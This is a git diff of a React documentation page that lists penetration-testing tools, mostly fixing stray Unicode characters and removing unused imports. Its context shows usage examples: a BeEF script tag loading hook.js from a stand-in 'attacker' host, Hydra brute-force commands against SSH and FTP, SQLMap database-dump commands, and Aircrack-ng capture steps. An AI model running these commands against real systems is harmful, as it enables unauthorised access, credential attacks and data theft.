@@ -3,13 +3,11 @@ import Navigation from '../components/Navigation';
 import './Documentation.css';
 import './PageTemplate.css'
 
-import { Frame, Image, Wallpaper } from 'lucide-react';
 import psychy1 from '../assets/wallpapers/demon-blood-art.png';
 import psychy2 from '../assets/wallpapers/eclipse.png';
 import psychy3 from '../assets/wallpapers/abstract.png';
 import psychy4 from '../assets/wallpapers/razing-fire.png';
 import psychy5 from '../assets/wallpapers/degle.png';
-import { CiDesktop } from 'react-icons/ci';
 
 
 const Documentation = () => {
@@ -280,13 +278,13 @@ const Documentation = () => {
                         </p>
 
                         <h3>BeEF (Browser Exploitation Framework)</h3>
-                        <p> <strong>Description:</strong> Browser hooking framework for client‑side attack modules and browser-based
-                            testing.​  <br />
+                        <p> <strong>Description:</strong> Browser hooking framework for client-side attack modules and browser-based
+                            testing.  <br />
                             <strong>Official / project URL:</strong> <a href="https://beefproject.com/​"> https://beefproject.com/ </a>    <br />
-                            <strong>Install / source (non‑GitHub):</strong> Installers/packaged versions are available on distro repos
+                            <strong>Install / source (non-GitHub):</strong> Installers/packaged versions are available on distro repos
                             (check your distribution); vendor docs available on the project site. (Often bundled in
-                            pentest distros.)​   <br />
-                            <strong>Common usage / commands / examples:​ </strong> <br />
+                            pentest distros.) <br />
+                            <strong>Common usage / commands / examples: </strong> <br />
                             Start server (example): run beef or ./beef from installed dir (depends on packaging)  <br />
                             Hook a browser by embedding: &lt; script src="http://attacker:3000/hook.js" &gt;  &lt;/script&gt;  <br />
                             Open UI: http://localhost:3000/ui/panel (default credentials vary; change immediately)  <br />
@@ -296,9 +294,9 @@ const Documentation = () => {
                             Config: /etc/beef/ (if packaged) or config.yaml inside app dir</p>
 
                         <h3>THC Hydra</h3>
-                        <p> <strong>Description: </strong>Parallelized login brute‑force tool for many network protocols (SSH, FTP, HTTP‑auth, etc.).  <br />
+                        <p> <strong>Description: </strong>Parallelized login brute-force tool for many network protocols (SSH, FTP, HTTP-auth, etc.).  <br />
                             <strong>Official / project URL:</strong> <a href="http://www.thc.org/thc-hydra/">http://www.thc.org/thc-hydra/</a>  <br />
-                            <strong>Install / source (non‑GitHub):</strong> apt install hydra (Debian package) or vendor tarball. <br />
+                            <strong>Install / source (non-GitHub):</strong> apt install hydra (Debian package) or vendor tarball. <br />
                             <strong>Common usage / commands / examples: </strong>  <br />
                             SSH brute force:  hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.100 -t 4 <br />
                             FTP (username list & password list): hydra -L users.txt -P pass.txt ftp://10.0.0.2 <br />
@@ -312,7 +310,7 @@ const Documentation = () => {
                         <h3>Nikto</h3>
                         <p> <strong>Description: </strong>Web server scanner that checks for thousands of potentially dangerous files, misconfigurations and common server problems.  <br />
                             <strong>Official / project URL:</strong> <a href="https://cirt.net/nikto/">https://cirt.net/nikto/</a>  <br />
-                            <strong>Install / source (non‑GitHub):</strong> Some distributions provide a nikto package (apt install nikto on repos that include it); otherwise download from the project site. <br />
+                            <strong>Install / source (non-GitHub):</strong> Some distributions provide a nikto package (apt install nikto on repos that include it); otherwise download from the project site. <br />
                             <strong>Common usage / commands / examples: </strong>  <br />
                             Basic scan: <br />
                             perl /usr/bin/nikto.pl -h http://example.com <br />
@@ -326,7 +324,7 @@ const Documentation = () => {
                         <h3>SQLMap</h3>
                         <p> <strong>Description: </strong>Automated scanner for discovering and exploiting SQL injection flaws and taking over DB servers.  <br />
                             <strong>Official / project URL:</strong> <a href="https://sqlmap.org/">https://sqlmap.org/</a>  <br />
-                            <strong>Install / source (non‑GitHub):</strong> apt install sqlmap (if available in your repo) or download package/tarball from project site. <br />
+                            <strong>Install / source (non-GitHub):</strong> apt install sqlmap (if available in your repo) or download package/tarball from project site. <br />
                             <strong>Common usage / commands / examples: </strong>  <br />
                             Enumerate DBs: sqlmap -u "http://target/?id=1" --dbs <br />
                             Dump table: sqlmap -u "http://target/?id=1" -D mydb -T users --dump <br />
@@ -336,11 +334,11 @@ const Documentation = () => {
                             Data / tamper scripts: /usr/share/sqlmap/tamper/ <br />
                         </p>
 
-                        <h3>Aircrack‑ng</h3>
+                        <h3>Aircrack-ng</h3>
                         <p>
-                            <strong>Description:</strong> Suite of tools for Wi‑Fi monitoring, packet capture, injection, and WEP/WPA cracking. <br />
+                            <strong>Description:</strong> Suite of tools for Wi-Fi monitoring, packet capture, injection, and WEP/WPA cracking. <br />
                             <strong>Official / project URL:</strong> <a href="https://www.aircrack-ng.org/">https://www.aircrack-ng.org/</a> <br />
-                            <strong>Install / source (non‑GitHub):</strong> apt install aircrack-ng or package from aircrack-ng site. <br />
+                            <strong>Install / source (non-GitHub):</strong> apt install aircrack-ng or package from aircrack-ng site. <br />
                             <strong>Common usage / commands / examples (typical workflow):</strong> <br />
                             Put interface into monitor mode: sudo airmon-ng start wlan0 <br />
                             Capture traffic: sudo airodump-ng wlan0mon -w capture <br />
@@ -467,9 +465,9 @@ const Documentation = () => {
                         <h3>Postman</h3>
                         <p> <strong>Description:</strong>GUI application for designing, testing, and documenting HTTP APIs. Includes features for request building, collections, environments, automated test scripts, mock servers, monitors, and collaboration. For CI/CD and automation use the CLI runner Newman (npm package). <br />
                             <strong>Official / project URL:</strong> <a href="https://www.postman.com/">https://www.postman.com/</a> <br />
-                            <strong>Install / source (non‑GitHub):</strong> <br />
+                            <strong>Install / source (non-GitHub):</strong> <br />
                             Official Linux .deb package: Download from Postman website and install with dpkg
-                            -i postman-&lt;version&gt;deb.​<br />
+                            -i postman-&lt;version&gt;deb. <br />
                             Snap package: snap install postman (if snap is available).<br />
                             Flatpak:Available via Flathub (optional).<br />
                             Newman (CLI runner):npm install -g newman(requires Node.js/npm).<br />
@@ -504,10 +502,10 @@ const Documentation = () => {
                             ○ Binary: /usr/local/bin/newman (or wherever npm installs global bins)<br />
                             ○ Node modules: /usr/lib/node_modules/newman/ or /usr/local/lib/node_modules/newman/<br />
                             <strong>Tips / notes for documentation:</strong> <br />
-                            ●​ Assume install method in doc (e.g., “Paths below assume installation using the official .deb on Debian/Ubuntu — snap and npm installs differ”). <br />
-                            ●​ Include short Newman/CI example and typical reporters (cli, junit, html via newman-reporter-html) for copy/paste usage. <br />
-                            ●​ Troubleshooting tips: permission issues when saving collections, syncing workspaces requiring sign-in, Newman version mismatches with Postman collection schema (use collection v2.1 for best compatibility).  <br />
-                            ●​ Legal/operational reminder: use test accounts and non-production endpoints when <br />
+                            Assume install method in doc (e.g., “Paths below assume installation using the official .deb on Debian/Ubuntu — snap and npm installs differ”). <br />
+                            Include short Newman/CI example and typical reporters (cli, junit, html via newman-reporter-html) for copy/paste usage. <br />
+                            Troubleshooting tips: permission issues when saving collections, syncing workspaces requiring sign-in, Newman version mismatches with Postman collection schema (use collection v2.1 for best compatibility).  <br />
+                            Legal/operational reminder: use test accounts and non-production endpoints when <br />
                             running automated tests that change data.
                         </p>
                     </div>
